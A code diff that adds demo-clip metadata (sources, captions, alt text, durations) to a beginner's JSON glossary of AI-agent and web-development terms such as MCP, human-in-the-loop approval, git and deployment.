       "shortDef": "API providers charge per million tokens, usually pricing input tokens (what you send) much lower than output tokens (what the AI writes back).",
       "analogy": "Reading a customer’s two-page email takes seconds, while writing a thoughtful two-page reply takes much more effort—so writing costs more.",
@@ -3301,6 +4889,14 @@
     },
     {
       "id": "rate-limit",
+      "visual": {
+        "id": "rate-limit",
+        "source": "GitHub REST API",
+        "reference": "https://docs.github.com/en/rest/rate-limit/rate-limit",
+        "caption": "Read the request limit and remaining allowance.",
+        "alt": "GitHub’s rate limit endpoint reports a limit of 60, with 14 requests used and 46 remaining in this session.",
+        "seconds": 9
+      },
       "term": "Rate Limit, Quota & Spending Cap",
       "shortDef": "Safeguards that cap requests per minute/day (rate limits and quotas) or monthly spend (prepaid balances, workspace caps, and alerts)—noting that some cloud budgets only send alerts rather than stopping charges.",
       "analogy": "Combining a prepaid $5 coffee card (with auto-reload off) and a per-minute order limit so a runaway bug cannot quietly run up a big tab.",
@@ -3309,6 +4905,14 @@
     },
     {
       "id": "local-model",
+      "visual": {
+        "id": "local-model",
+        "source": "Ollama · Qwen2.5",
+        "reference": "https://docs.ollama.com/cli",
+        "caption": "Run a model already installed on this computer.",
+        "alt": "ollama list shows a local Qwen2.5 model. After ollama run qwen2.5:0.5b, it answers Paris when asked for the capital of France.",
+        "seconds": 14
+      },
       "term": "Local Model (Ollama)",
       "shortDef": "An open-weights AI model downloaded and run directly on your own computer with zero cloud fees and full offline privacy.",
       "analogy": "Instead of calling a delivery kitchen every time you want toast, you keep a toaster right on your own kitchen counter.",
@@ -3317,6 +4921,14 @@
     },
     {
       "id": "ai-harness",
+      "visual": {
+        "id": "ai-harness",
+        "source": "Claude Code 2.1.346",
+        "reference": "https://code.claude.com/docs/en/commands",
+        "caption": "Explore the commands the app adds around the model.",
+        "alt": "Typing a slash opens Claude Code commands for working directories, context management and background sessions.",
+        "seconds": 6
+      },
       "term": "AI Harness",
       "shortDef": "The software shell wrapped around an LLM that manages its system prompt, context window, tool permissions, safety approvals, and step-by-step execution loop.",
       "analogy": "If the LLM is a powerful engine, the harness is the entire car—steering wheel, brakes, headlights, GPS, and seatbelts that make the engine actually drive somewhere useful.",
@@ -3325,6 +4937,14 @@
     },
     {
       "id": "ai-agent",
+      "visual": {
+        "id": "ai-agent",
+        "source": "Qwen2.5 · Llama Chat",
+        "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+        "caption": "Watch an agent use the clock to answer a question.",
+        "alt": "The agent requests access to a time tool. After approval it reads the returned timestamp and reports the date of the session.",
+        "seconds": 15
+      },
       "term": "AI Agent",
       "shortDef": "An LLM inside a harness that can plan multiple steps, use tools to inspect or change the real world, check the results, and keep going until a goal is finished.",
       "analogy": "A chatbot is a consultant who only texts you advice; an agent is an assistant with keys to the workshop who opens the files, fixes the drawer, tests it, and shows you the result.",
@@ -3333,6 +4953,14 @@
     },
     {
       "id": "tool-calling",
+      "visual": {
+        "id": "tool-calling",
+        "source": "Qwen2.5 · Llama Chat",
+        "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+        "caption": "See the exact tool requested before it runs.",
+        "alt": "Llama Chat asks permission to call get_info. After approval the model reports what its browser environment can do.",
+        "seconds": 14
+      },
       "term": "Tool Calling (Function Calling)",
       "shortDef": "The ability of an AI model to output a structured request asking its harness to run an action—such as reading a file, searching the web, or running a command.",
       "analogy": "A brain in a jar cannot turn a doorknob, so it passes a neatly written request slip to robotic hands that turn the knob and report what is behind the door.",
@@ -3341,6 +4969,14 @@
     },
     {
       "id": "mcp",
+      "visual": {
+        "id": "mcp",
+        "source": "Claude Code · MCP",
+        "reference": "https://code.claude.com/docs/en/mcp",
+        "caption": "Check the connection to a filesystem server.",
+        "alt": "Claude Code adds a local MCP server scoped to the current directory. The list command shows the files server connected.",
+        "seconds": 12
+      },
       "term": "MCP (Model Context Protocol)",
       "shortDef": "An open standard that lets any AI harness plug into external tools and data sources (like Google Drive, Slack, browsers, or databases) using one universal format.",
       "analogy": "USB-C for AI: before USB-C, every gadget needed its own weird cable; with MCP, one standard plug connects your AI to hundreds of tools.",
@@ -3349,6 +4985,14 @@
     },
     {
       "id": "agent-loop",
+      "visual": {
+        "id": "agent-loop",
+        "source": "Qwen2.5 · Llama Chat",
+        "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+        "caption": "Follow a question through a tool call and back to the answer.",
+        "alt": "The model requests the time, receives a timestamp after approval and uses the result to answer the question about the year.",
+        "seconds": 14
+      },
       "term": "Agent Loop (Think–Act–Observe)",
       "shortDef": "The repeating cycle an agent uses to solve multi-step tasks: think about the next step, call a tool, read the real output, and adjust until done.",
       "analogy": "How you assemble flat-pack furniture: look at the instructions, tighten one bolt, check if the leg wobbles, and move to the next step.",
@@ -3357,6 +5001,14 @@
     },
     {
       "id": "human-in-the-loop",
+      "visual": {
+        "id": "human-in-the-loop",
+        "source": "Qwen2.5 · Llama Chat",
+        "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+        "caption": "The tool waits for a decision.",
+        "alt": "Llama Chat shows a request to use get_datetime with Allow once and Deny buttons. Playback stops before either option is chosen.",
+        "seconds": 9
+      },
       "term": "Human-in-the-Loop Approval",
       "shortDef": "A safety checkpoint where an AI agent pauses for your explicit approval before editing files, running commands, sending external messages, or spending money—paired with least-privilege permissions.",
       "analogy": "A junior mechanic showing you the repair quote and waiting for your signature before ordering parts or touching the engine.",
@@ -3365,6 +5017,14 @@
     },
     {
       "id": "claude-md",
+      "visual": {
+        "id": "claude-md",
+        "source": "bat · Project files",
+        "reference": "https://github.com/sharkdp/bat",
+        "caption": "Read the instructions stored beside the app.",
+        "alt": "The bill splitter’s CLAUDE.md asks for a phone-friendly layout, prices in dollars, a JavaScript syntax check and a plain-language explanation.",
+        "seconds": 6
+      },
       "term": "CLAUDE.md (Project Instructions)",
       "shortDef": "A plain-English markdown file in a project folder that shares preferences, folder layout, and workflow conventions with an AI tool every session (helpful guidance, not a hard security boundary).",
       "analogy": "A house-sitter’s welcome note taped to the fridge: \"Water the fern on Tuesdays and follow the garden schedule\"—handy reminders, while real locks still handle security.",
@@ -3373,6 +5033,14 @@
     },
     {
       "id": "skills-and-rules",
+      "visual": {
+        "id": "skills-and-rules",
+        "source": "bat · Project files",
+        "reference": "https://github.com/sharkdp/bat",
+        "caption": "Open a project skill to see when and how to use it.",
+        "alt": "A SKILL.md file in the project’s skills directory lists checks for splitting a $60 bill and handling a group of zero.",
+        "seconds": 7
+      },
       "term": "Rules & Skills",
       "shortDef": "Reusable instruction booklets you save once so an AI harness always follows specific standards (rules) or knows step-by-step playbooks for specialized tasks (skills).",
       "analogy": "Rules are everyday kitchen hygiene (\"wash hands first\"); skills are specific recipe cards you pull off the shelf only when baking sourdough.",
@@ -3381,6 +5049,14 @@
     },
     {
       "id": "terminal",
+      "visual": {
+        "id": "terminal",
+        "source": "Bash · ttyd",
+        "reference": "https://github.com/tsl0922/ttyd",
+        "caption": "List the files, then read the start of one.",
+        "alt": "Bash changes into my-website. ls lists app.js, index.html and styles.css. The head command prints the first three lines of index.html.",
+        "seconds": 9
+      },
       "term": "Terminal (Command Line / Shell)",
       "shortDef": "A text-based window for talking directly to your computer’s operating system—doing the same things as clicking folders and buttons, just by typing short commands.",
       "analogy": "Clicking icons is pointing at pictures on a restaurant menu; the terminal is speaking directly to the kitchen in crisp shorthand.",
@@ -3389,6 +5065,14 @@
     },
     {
       "id": "cli",
+      "visual": {
+        "id": "cli",
+        "source": "Bash · ttyd",
+        "reference": "https://github.com/tsl0922/ttyd",
+        "caption": "Each program answers the same --version flag.",
+        "alt": "The terminal shows the installed versions of Git, Node.js and Claude Code after three commands.",
+        "seconds": 10
+      },
       "term": "CLI (Command-Line Interface)",
       "shortDef": "Any program you run by typing its name inside the terminal rather than clicking a graphical window icon.",
       "analogy": "Like texting a personal assistant quick commands instead of tapping through six screens of a mobile app.",
@@ -3397,6 +5081,14 @@
     },
     {
       "id": "claude-code",
+      "visual": {
+        "id": "claude-code",
+        "source": "Claude Code 2.1.346",
+        "reference": "https://code.claude.com/docs/en/quickstart",
+        "caption": "Open the project and type a request at the Claude prompt.",
+        "alt": "In Bash, cd my-website opens the project folder. Running claude starts Claude Code. The request to add a dark mode toggle to the navigation bar is ready to send.",
+        "seconds": 11
+      },
       "term": "Claude Code CLI",
       "shortDef": "Anthropic’s terminal-based AI coding agent that lives right inside your project folder, reads your files, suggests edits with visual diffs, and runs commands with your approval.",
       "analogy": "Instead of emailing screenshots of your room to an interior designer, Claude Code walks right into the room with a tape measure and helps rearrange the furniture while you supervise.",
@@ -3405,6 +5097,14 @@
     },
     {
       "id": "working-directory",
+      "visual": {
+        "id": "working-directory",
+        "source": "Bash · ttyd",
+        "reference": "https://github.com/tsl0922/ttyd",
+        "caption": "Compare the paths before and after cd.",
+        "alt": "The second pwd ends in my-website. Running ls there shows the three files in that directory.",
+        "seconds": 9
+      },
       "term": "Working Directory (pwd & cd)",
       "shortDef": "The exact folder your terminal is currently standing inside—every command or AI CLI you launch looks in this folder first.",
       "analogy": "Think of folders like rooms in a house: `pwd` asks \"Which room am I standing in?\", `ls` looks around the room, and `cd` walks into another room.",
@@ -3413,6 +5113,14 @@
     },
     {
       "id": "diff",
+      "visual": {
+        "id": "diff",
+        "source": "Git",
+        "reference": "https://git-scm.com/docs",
+        "caption": "The minus line leaves. The plus line replaces it.",
+        "alt": "In the Git diff for styles.css, the button background changes from slategray in red to seagreen in green.",
+        "seconds": 6
+      },
       "term": "Diff (Code Difference View)",
       "shortDef": "A side-by-side or line-by-line highlight showing removed lines in red (`-`) and newly added lines in green (`+`) before or after an edit.",
       "analogy": "Track Changes in a Word or Google Doc—you do not have to reread the whole document, just the lines highlighted in red and green.",
@@ -3421,6 +5129,14 @@
     },
     {
       "id": "compact-command",
+      "visual": {
+        "id": "compact-command",
+        "source": "Claude Code 2.1.346",
+        "reference": "https://code.claude.com/docs/en/commands",
+        "caption": "Type /compact to see what the command does.",
+        "alt": "Claude Code offers /compact to summarize a conversation and /autocompact to set the automatic threshold. The menu is open and neither command has run.",
+        "seconds": 6
+      },
       "term": "/compact (Context Compaction)",
       "shortDef": "A slash command in AI CLIs like Claude Code that summarizes a long, messy conversation into clean bullet notes to free up space in the context window.",
       "analogy": "Clearing twenty coffee-stained scratch pads off your desk and keeping one crisp sticky note with the decisions you actually care about.",
@@ -3429,6 +5145,14 @@
     },
     {
       "id": "git",
+      "visual": {
+        "id": "git",
+        "source": "Git",
+        "reference": "https://git-scm.com/docs",
+        "caption": "First find the modified file, then inspect its edits.",
+        "alt": "git status --short marks styles.css with M. git diff shows the change to the background color.",
+        "seconds": 7
+      },
       "term": "Git (Version Control)",
       "shortDef": "A free time-machine system for project folders that tracks every change you make and lets you inspect diffs or roll back to an earlier working version.",
       "analogy": "Video game save slots for your files: before trying a bold experiment, you save the game so you can recover cleanly.",
@@ -3437,6 +5161,14 @@
     },
     {
       "id": "commit",
+      "visual": {
+        "id": "commit",
+        "source": "Git",
+        "reference": "https://git-scm.com/docs",
+        "caption": "The newest snapshot sits at the top of this history.",
+        "alt": "Git lists three commits for the form, calculation and phone layout. git show lists the file changed by the latest commit.",
+        "seconds": 8
+      },
       "term": "Git Commit (Save Point)",
       "shortDef": "A labeled snapshot of your project files saved into Git’s history at a moment when everything works nicely.",
       "analogy": "Taking a dated photograph of your Lego castle after finishing each tower, so if the roof collapses you know exactly how to rebuild.",
@@ -3445,6 +5177,14 @@
     },
     {
       "id": "html",
+      "visual": {
+        "id": "html",
+        "source": "bat · Project files",
+        "reference": "https://github.com/sharkdp/bat",
+        "caption": "Find the heading, two inputs, button and output in the HTML.",
+        "alt": "The bill splitter’s index.html contains an h1, labeled number fields, a Calculate button and an output element.",
+        "seconds": 6
+      },
       "term": "HTML (Structure)",
       "shortDef": "The skeleton of every webpage—plain text tags that define headings, paragraphs, images, links, and buttons.",
       "analogy": "If a website is a house, HTML is the wooden frame, walls, doors, and rooms before any paint or electricity goes in.",
@@ -3453,6 +5193,14 @@
     },
     {
       "id": "css",
+      "visual": {
+        "id": "css",
+        "source": "bat · Project files",
+        "reference": "https://github.com/sharkdp/bat",
+        "caption": "Find the lines that give Calculate its color and rounded corners.",
+        "alt": "The CSS button rule sets a seagreen background, white text, padding and a border radius.",
+        "seconds": 6
+      },
       "term": "CSS (Styling)",
       "shortDef": "The design rules that control how a website looks—colors, fonts, spacing, rounded corners, dark mode, and mobile layout.",
       "analogy": "The paint colors, lighting, furniture, and interior design that make the bare HTML house look inviting.",
@@ -3461,6 +5209,13 @@
     },
     {
       "id": "javascript",
+      "visual": {
+        "id": "javascript",
+        "source": "Bill splitter · Chromium",
+        "caption": "Enter $60 and three people, then press Calculate.",
+        "alt": "The JavaScript in the running bill splitter calculates $20.00 each from a total of $60 and a group size of three.",
+        "seconds": 5
+      },
       "term": "JavaScript (Interactivity)",
       "shortDef": "The programming language built into every web browser that makes pages respond when you click buttons, type text, calculate totals, or save data.",
       "analogy": "The wiring and plumbing inside the house—flipping a switch turns on the light, and turning a faucet makes water flow.",
@@ -3469,6 +5224,14 @@
     },
     {
       "id": "mini-spec",
+      "visual": {
+        "id": "mini-spec",
+        "source": "bat · Project files",
+        "reference": "https://github.com/sharkdp/bat",
+        "caption": "Finish the brief with a result you can test.",
+        "alt": "BRIEF.md describes the bill splitter, the two inputs, the button and the expected result of $20 per person for a $60 bill.",
+        "seconds": 5
+      },
       "term": "Mini-Spec (Product Brief)",
       "shortDef": "A short, structured plain-English description of who a website or app is for, what sections or features it needs, and what vibe it should have—written before prompting AI.",
       "analogy": "Sketching a floor plan on a napkin before telling a carpenter to start cutting wood.",
@@ -3477,6 +5240,14 @@
     },
     {
       "id": "deployment",
+      "visual": {
+        "id": "deployment",
+        "source": "curl · marain.fun",
+        "reference": "https://marain.fun/",
+        "caption": "Check that the published site responds.",
+        "alt": "A request to marain.fun returns HTTP 200. A second request retrieves the title of the deployed page.",
+        "seconds": 9
+      },
       "term": "Deployment (Publishing Live)",
       "shortDef": "Uploading your website or app files from your personal computer to a hosting server so anyone with a link can open it on the internet.",
       "analogy": "Moving a bakery’s test muffins out of your home kitchen and into a storefront window with a street address.",
@@ -3485,6 +5256,14 @@
     },
     {
       "id": "state",
+      "visual": {
+        "id": "state",
+        "source": "TodoMVC · JavaScript",
+        "reference": "https://todomvc.com/examples/javascript-es6/dist/",
+        "caption": "Check off an item and watch the count change.",
+        "alt": "After two tasks are added, Buy milk is checked off and Walk the dog stays active. The counter reads one item left.",
+        "seconds": 7
+      },
       "term": "App State",
       "shortDef": "All the live, changing information an app keeps track of right now—like which habits are checked off, what is in your cart, or whether dark mode is on.",
       "analogy": "A restaurant’s whiteboard of active orders: every time a dish is ordered or delivered, the whiteboard updates to reflect reality.",
@@ -3493,6 +5272,13 @@
     },
     {
       "id": "local-storage",
+      "visual": {
+        "id": "local-storage",
+        "source": "Marain · Chromium",
+        "caption": "Reload Marain and check the saved lesson.",
+        "alt": "The user bookmarks the first lesson in Marain. After a reload the same browser still shows it in Saved lessons.",
+        "seconds": 7
+      },
       "term": "LocalStorage & Databases",
       "shortDef": "Ways an app remembers data after reload—`localStorage` saves small non-sensitive data inside one browser, while a backend database stores shared data and protects secrets.",
       "analogy": "LocalStorage is a personal notebook in your own backpack (never put secrets in it); a cloud database with access rules is a shared vault that multiple devices can read safely.",
@@ -3501,6 +5287,12 @@
     },
     {
       "id": "mvp",
+      "visual": {
+        "id": "mvp",
+        "source": "Bill splitter · Chromium",
+        "caption": "Two inputs and one action are enough to split a bill.",
+        "alt": "The running calculator shows a $48 bill divided among four people, giving $12.00 each."
+      },
       "term": "MVP (Minimum Viable Product)",
       "shortDef": "The smallest, simplest version of your app idea that actually solves the core problem—built first before adding fancy extras.",
       "analogy": "Building a sturdy skateboard that rolls today rather than waiting six months to finish a flying car.",
@@ -3509,6 +5301,14 @@
     },
     {
       "id": "console-error",
+      "visual": {
+        "id": "console-error",
+        "source": "Node.js",
+        "reference": "https://nodejs.org/api/errors.html",
+        "caption": "Follow the caret to the misspelled variable.",
+        "alt": "Node reports a ReferenceError on line 3 of split.js. The code declares total but tries to divide totla by people.",
+        "seconds": 8
+      },
       "term": "Console & Error Message",
       "shortDef": "The browser or terminal’s behind-the-scenes diagnostic log where programs print exact clues (file name, line number, and reason) whenever something breaks.",
       "analogy": "The check-engine diagnostic code a mechanic plugs into your car—even if you cannot fix the engine yourself, handing the exact code to AI lets it spot the broken wire immediately.",
@@ -3517,6 +5317,13 @@
     },
     {
       "id": "frontend-backend",
+      "visual": {
+        "id": "frontend-backend",
+        "source": "Marain · Local server",
+        "caption": "Ask the same server for a web page and its data.",
+        "alt": "One request returns the Marain HTML title. A second reads the curriculum JSON, showing the first phrasebook term and the count of 50 terms.",
+        "seconds": 13
+      },
       "term": "Frontend vs. Backend",
       "shortDef": "The frontend is everything users see and click on their screen; the backend is the behind-the-scenes server that safely handles logins, shared databases, and secret API keys.",
       "analogy": "The frontend is the dining room of a restaurant; the backend is the kitchen and supply vault where ingredients and secret recipes stay safe.",
